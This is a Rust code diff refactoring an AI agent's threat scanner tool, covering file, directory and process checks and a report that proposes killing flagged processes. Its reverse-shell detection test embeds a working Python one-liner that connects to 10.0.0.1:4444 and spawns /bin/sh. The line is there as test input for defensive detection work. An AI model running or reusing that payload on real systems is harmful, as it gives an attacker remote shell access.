@@ -5,11 +5,12 @@
 use super::{AgentTool, ToolContext};
 use async_trait::async_trait;
 use miette::{IntoDiagnostic, Result, miette};
-use ollama_rs::generation::tools::{ToolFunctionInfo, ToolInfo, ToolType};
+use ollama_rs::generation::tools::ToolInfo;
 use schemars::JsonSchema;
 use serde::Deserialize;
 use serde_json::Value;
 use sha2::{Digest, Sha256};
+use std::fmt::Write as _;
 use std::fs::File;
 use std::io::Read;
 use std::path::Path;
@@ -42,20 +43,7 @@ impl AgentTool for ThreatScannerTool {
     }
 
     fn tool_info(&self) -> ToolInfo {
-        let mut settings = schemars::generate::SchemaSettings::draft07();
-        settings.inline_subschemas = true;
-        let payload = settings
-            .into_generator()
-            .into_root_schema_for::<ThreatScanArgs>();
-
-        ToolInfo {
-            tool_type: ToolType::Function,
-            function: ToolFunctionInfo {
-                name: self.name().to_string(),
-                description: self.description().to_string(),
-                parameters: payload,
-            },
-        }
+        crate::tools::build_tool_info::<ThreatScanArgs>(self)
     }
 
     async fn execute(&self, args: &Value, _context: ToolContext) -> Result<String> {
@@ -63,21 +51,12 @@ impl AgentTool for ThreatScannerTool {
         let target_type = typed_args.target_type.to_lowercase();
 
         match target_type.as_str() {
-            "file" => {
-                self.scan_file_target(typed_args.target_path.as_deref())
-                    .await
-            }
-            "directory" => {
-                self.scan_directory_target(
-                    typed_args.target_path.as_deref(),
-                    typed_args.deep_scan.unwrap_or(false),
-                )
-                .await
-            }
-            "process" => {
-                self.scan_process_target(typed_args.target_path.as_deref())
-                    .await
-            }
+            "file" => self.scan_file_target(typed_args.target_path.as_deref()),
+            "directory" => self.scan_directory_target(
+                typed_args.target_path.as_deref(),
+                typed_args.deep_scan.unwrap_or(false),
+            ),
+            "process" => self.scan_process_target(typed_args.target_path.as_deref()),
             _ => Err(miette!(
                 "Invalid target_type '{}'. Supported: 'file', 'directory', 'process'",
                 typed_args.target_type
@@ -97,13 +76,13 @@ impl ThreatScannerTool {
             if n == 0 {
                 break;
             }
-            hasher.update(&buffer[..n]);
+            hasher.update(buffer.get(..n).unwrap_or(&[]));
         }
         let result = hasher.finalize();
-        let hex = result
-            .iter()
-            .map(|b| format!("{:02x}", b))
-            .collect::<String>();
+        let mut hex = String::with_capacity(result.len() * 2);
+        for b in result {
+            let _ = write!(hex, "{:02x}", b);
+        }
         Ok(hex)
     }
 
@@ -154,7 +133,7 @@ impl ThreatScannerTool {
     }
 
     /// Executable threat logic for single files
-    async fn scan_file_target(&self, path_str: Option<&str>) -> Result<String> {
+    fn scan_file_target(&self, path_str: Option<&str>) -> Result<String> {
         let path_raw =
             path_str.ok_or_else(|| miette!("'target_path' is required for file scans"))?;
         let path = Path::new(path_raw);
@@ -228,7 +207,7 @@ impl ThreatScannerTool {
     }
 
     /// Executable threat logic for directory trees
-    async fn scan_directory_target(&self, path_str: Option<&str>, deep: bool) -> Result<String> {
+    fn scan_directory_target(&self, path_str: Option<&str>, deep: bool) -> Result<String> {
         let path_raw =
             path_str.ok_or_else(|| miette!("'target_path' is required for directory scans"))?;
         let path = Path::new(path_raw);
@@ -348,118 +327,127 @@ impl ThreatScannerTool {
     }
 
     /// Executable threat logic for running processes
-    async fn scan_process_target(&self, filter: Option<&str>) -> Result<String> {
-        let mut sys = System::new_all();
-        sys.refresh_all();
+    fn scan_process_target(&self, filter: Option<&str>) -> Result<String> {
+        scan_process_target_report(filter)
+    }
+}
 
-        let mut total_processes = 0;
-        let mut threat_procs = Vec::new();
+pub(crate) fn scan_process_target_report(filter: Option<&str>) -> Result<String> {
+    let scanner = ThreatScannerTool;
+    let mut sys = System::new_all();
+    sys.refresh_all();
 
-        for (pid, process) in sys.processes() {
-            total_processes += 1;
-            let name = process.name().to_string_lossy().into_owned();
+    let mut total_processes = 0;
+    let mut threat_procs = Vec::new();
 
-            // Apply process name or PID filter if supplied
-            if let Some(f) = filter {
-                let pid_str = pid.to_string();
-                if !name.contains(f) && pid_str != f {
-                    continue;
-                }
-            }
+    for (pid, process) in sys.processes() {
+        total_processes += 1;
+        let name = process.name().to_string_lossy().into_owned();
 
-            let exe_path_opt = process.exe();
-
-            // Check heuristic 1: Processes executing with deleted or missing executable files
-            if exe_path_opt.is_none() {
-                // Ignore standard kernel threads/daemons which don't have disk executables (usually have empty exe but are core)
-                // PIDs under 100 or specific platform features are usually excluded from this check
-                let pid_val = pid.as_u32();
-                if pid_val > 100 && name != "kernel_task" {
-                    threat_procs.push((
-                        pid_val,
-                        name.clone(),
-                        "N/A".to_string(),
-                        "Missing Executable Disk Source (Suspicious memory process)".to_string(),
-                        "CRITICAL",
-                    ));
-                }
+        // Apply process name or PID filter if supplied
+        if let Some(f) = filter {
+            let pid_str = pid.to_string();
+            if !name.contains(f) && pid_str != f {
                 continue;
             }
+        }
 
-            let exe_path = exe_path_opt.unwrap();
-            let path_str = exe_path.to_string_lossy().into_owned();
-
-            // Check heuristic 2: Running executable out of high-risk temporary paths
-            if path_str.contains("/tmp/")
-                || path_str.contains("/var/tmp/")
-                || path_str.contains("/dev/shm/")
-                || path_str.contains("/private/tmp/")
-            {
+        // Check heuristic 1: Processes executing with deleted or missing executable files
+        let Some(exe_path) = process.exe() else {
+            // Ignore standard kernel threads/daemons which don't have disk executables (usually have empty exe but are core)
+            // PIDs under 100 or specific platform features are usually excluded from this check
+            let pid_val = pid.as_u32();
+            if pid_val > 100 && name != "kernel_task" {
                 threat_procs.push((
-                    pid.as_u32(),
+                    pid_val,
                     name.clone(),
                     "N/A".to_string(),
-                    format!("Process running from writable temp path: {}", path_str),
-                    "CRITICAL",
-                ));
-                continue;
-            }
-
-            // Check heuristic 3: Match hash of executable binary if it exists on disk
-            if exe_path.exists()
-                && let Ok(hash) = self.compute_sha256(exe_path)
-                && hash == MOCK_BAD_HASH
-            {
-                threat_procs.push((
-                    pid.as_u32(),
-                    name.clone(),
-                    hash,
-                    "Matched known malicious threat hash signature (MOCK_BAD_HASH).".to_string(),
+                    "Missing Executable Disk Source (Suspicious memory process)".to_string(),
                     "CRITICAL",
                 ));
             }
+            continue;
+        };
+
+        let path_str = exe_path.to_string_lossy().into_owned();
+
+        // Check heuristic 2: Running executable out of high-risk temporary paths
+        if path_str.contains("/tmp/")
+            || path_str.contains("/var/tmp/")
+            || path_str.contains("/dev/shm/")
+            || path_str.contains("/private/tmp/")
+        {
+            threat_procs.push((
+                pid.as_u32(),
+                name.clone(),
+                "N/A".to_string(),
+                format!("Process running from writable temp path: {}", path_str),
+                "CRITICAL",
+            ));
+            continue;
         }
 
-        let mut status = "SAFE";
-        if !threat_procs.is_empty() {
-            status = "CRITICAL PROCESS ANOMALIES FOUND";
+        // Check heuristic 3: Match hash of executable binary if it exists on disk
+        if exe_path.exists()
+            && let Ok(hash) = scanner.compute_sha256(exe_path)
+            && hash == MOCK_BAD_HASH
+        {
+            threat_procs.push((
+                pid.as_u32(),
+                name.clone(),
+                hash,
+                "Matched known malicious threat hash signature (MOCK_BAD_HASH).".to_string(),
+                "CRITICAL",
+            ));
         }
-
-        let mut report = "# 🛡️ Cybersecurity Diagnostics Report: Process Audit\n\n".to_string();
-        report.push_str(&format!(
-            "* **System Running Processes**: `{}`\n",
-            total_processes
-        ));
-        report.push_str(&format!("* **Security Status**: **{}**\n\n", status));
-
-        if !threat_procs.is_empty() {
-            report.push_str("### 🚨 Critical Process Anomalies Detected\n");
-            report.push_str("| PID | Process Name | Binary SHA-256 | Triggered Indicator / Heuristic | Risk Level |\n");
-            report.push_str("|-----|--------------|----------------|---------------------------------|------------|\n");
-            for (pid, name, hash, desc, risk) in &threat_procs {
-                report.push_str(&format!(
-                    "| `{}` | `{}` | `{}` | {} | **{}** |\n",
-                    pid, name, hash, desc, risk
-                ));
-            }
-            report.push_str("\n### 🛠️ Incident Containment Plan\n");
-            report.push_str("1. **Kill Hostile Process**: Kill suspicious processes immediately using the `kill_process` tool:\n");
-            for (pid, name, _, _, _) in &threat_procs {
-                report.push_str(&format!("   - `kill_process(pid: \"{}\", signal: \"KILL\")` to terminate hostile `{}`\n", pid, name));
-            }
-            report.push_str("2. **Isolate Socket**: Check open ports using `list_network_sockets` and filter by the suspicious PIDs.\n");
-        } else {
-            report.push_str("✅ All scanned active processes are running safely from authorized system directories with verified disk sources.\n");
-        }
-
-        Ok(report)
     }
+
+    let mut status = "SAFE";
+    if !threat_procs.is_empty() {
+        status = "CRITICAL PROCESS ANOMALIES FOUND";
+    }
+
+    let mut report = "# 🛡️ Cybersecurity Diagnostics Report: Process Audit\n\n".to_string();
+    report.push_str(&format!(
+        "* **System Running Processes**: `{}`\n",
+        total_processes
+    ));
+    report.push_str(&format!("* **Security Status**: **{}**\n\n", status));
+
+    if !threat_procs.is_empty() {
+        report.push_str("### 🚨 Critical Process Anomalies Detected\n");
+        report.push_str("| PID | Process Name | Binary SHA-256 | Triggered Indicator / Heuristic | Risk Level |\n");
+        report.push_str("|-----|--------------|----------------|---------------------------------|------------|\n");
+        for (pid, name, hash, desc, risk) in &threat_procs {
+            report.push_str(&format!(
+                "| `{}` | `{}` | `{}` | {} | **{}** |\n",
+                pid, name, hash, desc, risk
+            ));
+        }
+        report.push_str("\n### 🛠️ Incident Containment Plan\n");
+        report.push_str("1. **Kill Hostile Process**: Kill suspicious processes immediately using the `kill_process` tool:\n");
+        for (pid, name, _, _, _) in &threat_procs {
+            report.push_str(&format!(
+                "   - `kill_process(pid: \"{}\", signal: \"KILL\")` to terminate hostile `{}`\n",
+                pid, name
+            ));
+        }
+        report.push_str("2. **Isolate Socket**: Check open ports using `list_network_sockets` and filter by the suspicious PIDs.\n");
+    } else {
+        report.push_str("✅ All scanned active processes are running safely from authorized system directories with verified disk sources.\n");
+    }
+
+    Ok(report)
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
     use std::io::Write;
+
+    fn scan_sample(path: &str, content: &str) -> Vec<&'static str> {
+        ThreatScannerTool.scan_content_heuristics(Path::new(path), content)
+    }
 
     #[test]
     fn test_sha256_calculation() {
@@ -492,25 +480,25 @@ mod tests {
 
     #[test]
     fn test_reverse_shell_heuristics() {
-        let scanner = ThreatScannerTool;
-        let test_path = Path::new("/tmp/test_suspicious.py");
-
-        // Match interactive socket PTY spawner heuristic
-        let malicious_content = "import socket,pty,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect(('10.0.0.1',4444)); os.dup2(s.fileno(),0); pty.spawn('/bin/sh')";
-        let alarms = scanner.scan_content_heuristics(test_path, malicious_content);
-
-        assert!(alarms.contains(&"High-risk execution path (Writable Temporary Directory)"));
-        assert!(alarms.contains(&"Interactive PTY terminal spawner (pty.spawn)"));
-        assert!(alarms.contains(&"Socket command executor loop (Reverse shell spawner)"));
+        let alarms = scan_sample(
+            "/tmp/test_suspicious.py",
+            "import socket,pty,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect(('10.0.0.1',4444)); os.dup2(s.fileno(),0); pty.spawn('/bin/sh')",
+        );
+        for expected in [
+            "High-risk execution path (Writable Temporary Directory)",
+            "Interactive PTY terminal spawner (pty.spawn)",
+            "Socket command executor loop (Reverse shell spawner)",
+        ] {
+            assert!(alarms.contains(&expected));
+        }
     }
 
     #[test]
     fn test_clean_file_heuristics() {
-        let scanner = ThreatScannerTool;
-        let clean_path = Path::new("/Users/developer/projects/tempest/src/main.rs");
-        let clean_content = "fn main() { println!(\"Hello World\"); }";
-
-        let alarms = scanner.scan_content_heuristics(clean_path, clean_content);
+        let alarms = scan_sample(
+            "/Users/developer/projects/tempest/src/main.rs",
+            "fn main() { println!(\"Hello World\"); }",
+        );
         assert!(
             alarms.is_empty(),
             "Expected clean files to trip zero security alarms."
